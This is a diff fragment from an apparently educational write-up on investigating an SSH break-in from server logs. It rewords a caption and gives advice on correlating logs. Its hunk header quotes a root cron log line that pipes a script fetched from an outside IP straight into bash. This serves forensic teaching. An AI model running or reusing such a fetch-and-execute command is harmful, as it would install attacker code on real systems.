@@ -47,7 +47,7 @@ CRON[2601]: (root) CMD (curl -s http://203.0.113.77/u.sh | bash)
 
 **Correlation:** use UTC everywhere, line up the IP across web, SSH and firewall logs, and note the server's own clock offset if any.
 
-**Visual:** the step-through "Nine days on the internet" shows the SSH log volume per day, the first success, and the follow-on actions on a timeline.
+**Interactive:** Nine days on the internet. A server with an open SSH port. On day six the noise turns into a break-in, and one line shows it.
 
 ## Watch it done
 
